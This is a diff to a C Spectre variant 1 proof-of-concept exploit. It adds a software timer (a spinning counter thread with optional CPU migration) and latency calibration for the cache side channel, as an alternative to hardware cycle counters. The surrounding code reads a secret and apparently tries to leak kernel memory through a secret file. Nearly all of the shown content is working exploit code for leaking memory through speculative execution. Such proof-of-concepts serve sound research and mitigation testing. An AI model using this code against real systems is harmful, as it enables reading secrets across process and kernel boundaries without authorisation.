@@ -16,6 +16,10 @@
 #include <unistd.h>
 #include <sys/mman.h>
 #include <string.h>
+#include <sched.h>
+#if defined USE_THREAD_COUNTER
+#include <pthread.h>
+#endif
 
 /********************************************************************
 Victim code.
@@ -101,6 +105,7 @@ static inline void flush(void *addr) {
 }
 #endif
 
+#if defined USE_CPU_COUNTER
 #ifdef __x86_64__
 static inline uint64_t timed_read(volatile uint8_t *addr) {
     register uint64_t time1, time2;
@@ -124,14 +129,81 @@ static inline uint64_t timed_read(volatile uint8_t *addr) {
     return (uint64_t) time;
 }
 #endif
+#elif defined USE_THREAD_COUNTER
+
+volatile uint64_t counter = 0;
+uint64_t miss_min = 0;
+void *inc_counter(void *a) {
+#ifdef THREAD_MIGRATION
+    cpu_set_t cpuset;
+    int cpu = sched_getcpu();
+    int ncpu;
+
+
+    if (cpu == 0)
+        ncpu = cpu + 1;
+    else
+        ncpu = cpu - 1;
+
+    CPU_ZERO(&cpuset);       //clears the cpuset
+    CPU_SET( ncpu , &cpuset); //set CPU 2 on cpuset
+
+    if (pthread_setaffinity_np(pthread_self(), sizeof(cpuset), &cpuset)) {
+        perror("pthread_setaffinity_np: ");
+    }
+
+    printf("Counter thread running on %d, migrated from %d\n", ncpu, cpu);
+#endif
+    while (1) {
+        counter++;
+        __sync_synchronize();
+    }
+}
+
+// timing and flush methods copied from https://github.com/lgeek/spec_poc_arm
+static uint64_t timed_read(volatile uint8_t *addr) {
+    uint64_t ns = counter;
+    uint64_t delta;
+    int junk = 0;
+
+retry_read:
+    __sync_synchronize();
+    junk = *addr;
+    __sync_synchronize();
+    delta = counter - ns;
+    if (delta == 0)
+        goto retry_read;
+    return delta;
+}
+
+uint64_t measure_latency() {
+    uint64_t ns;
+    uint64_t min = 0xFFFFF;
+
+    for (int r = 0; r < 300; r++) {
+        flush(&array1[0]);
+        ns = timed_read(&array1[0]);
+        if (ns < min) min = ns;
+    }
+
+    return min;
+}
+#endif
 
 /********************************************************************
 Analysis code
 ********************************************************************/
+/* assume cache hit if time <= threshold */
+#ifdef USE_THREAD_COUNTER
+#define CACHE_HIT_THRESHOLD miss_min
+#elif defined USE_CPU_COUNTER
 #ifdef __arm__
-#define CACHE_HIT_THRESHOLD 20 /* assume cache hit if time <= threshold */
+#define CACHE_HIT_THRESHOLD 20
 #else
-#define CACHE_HIT_THRESHOLD 80 /* assume cache hit if time <= threshold */
+#define CACHE_HIT_THRESHOLD 80
+#endif
+#else
+#error "A method to read the side channel is required !"
 #endif
 /* Report best guess in value[0] and runner-up in value[1] */
 void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
@@ -206,6 +278,13 @@ int main(int argc,
   uint8_t *addr_spectre;
   const char secret_to_guess[128];
 
+  int cpu = sched_getcpu();
+  printf("Spectre V1: Running on cpu %d\n", cpu);
+#ifdef USE_CPU_COUNTER
+  printf("Using hardware CPU counters to estimate timing\n");
+#elif defined USE_THREAD_COUNTER
+  printf("Using counting thread to estimate timing\n");
+#endif
 
   if (access(SPECTRE_SECRET_FILE, R_OK) != -1) {
     leak_kernel = 1;
@@ -260,6 +339,27 @@ int main(int argc,
 
   for (i = 0; i < ARRAY2_SIZE; i++)
     array2[i] = 'A'; /* write to array2 so in RAM not copy-on-write zero pages */
+
+
+#if defined USE_THREAD_COUNTER
+  pthread_t inc_counter_thread;
+  if (pthread_create(&inc_counter_thread, NULL, inc_counter, NULL)) {
+      fprintf(stderr, "Error creating thread\n");
+      return 1;
+  }
+    // let the bullets fly a bit ....
+  while (counter < 10000000);
+    __sync_synchronize();
+
+retry:
+  miss_min = measure_latency();
+  if (miss_min == 0) {
+        fprintf(stderr, "Unreliable access timing\n");
+        goto retry;
+  }
+  miss_min -= 1;
+  printf("Cache hit estimation estimated at %d thread counter loops\n", miss_min);
+#endif
 
   printf("Reading %d bytes:\n", len);
   while (--len >= 0) {
